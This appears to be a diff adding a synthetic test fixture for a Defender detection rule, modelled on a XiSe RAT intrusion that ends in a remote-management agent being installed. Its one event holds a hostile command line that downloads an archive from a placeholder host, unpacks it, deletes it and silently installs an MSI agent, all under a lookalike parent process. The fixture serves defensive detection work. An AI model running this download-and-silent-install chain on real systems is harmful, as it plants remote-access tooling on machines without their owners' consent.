@@ -1,0 +1,26 @@
+{
+  "synthetic": true,
+  "source": "synthetic; https://github.com/PaloAltoNetworks/Unit42-timely-threat-intel/blob/main/2026-12-02-Disk-image-uses-Side-Loading-and-Steganography-for-XiSe-RAT-leading-to-an-RMM-Agent.txt ; https://www.manageengine.com/products/desktop-central/help/device-onboarding/silent-agent-installation.html",
+  "platform": "defender",
+  "tables": [
+    "DeviceProcessEvents"
+  ],
+  "label": "malicious",
+  "variant": "XiSe RAT one-liner: curl -> tar -> del -> msiexec UEMSAgent.msi with transform",
+  "expect_alert": true,
+  "result": "not run (no KQL runner in this repo); expected outcome reasoned from the query, not executed",
+  "events": [
+    {
+      "_table": "DeviceProcessEvents",
+      "Timestamp": "2026-12-02T08:00:10Z",
+      "DeviceId": "dev1",
+      "DeviceName": "host1",
+      "AccountName": "admin1",
+      "FileName": "msiexec.exe",
+      "ProcessCommandLine": "msiexec /i C:\\111a\\UEMSAgent.msi TRANSFORMS=C:\\111a\\UEMSAgent.mst /qn",
+      "InitiatingProcessFileName": "cmd.exe",
+      "InitiatingProcessCommandLine": "cmd.exe /c curl -o C:\\111a.zip https://bucket.example.invalid/111a.zip && tar -xf C:\\111a.zip -C C:\\111a && del C:\\111a.zip && msiexec /i C:\\111a\\UEMSAgent.msi TRANSFORMS=C:\\111a\\UEMSAgent.mst /qn",
+      "InitiatingProcessParentFileName": "UserOOBEBrokeu.exe"
+    }
+  ]
+}
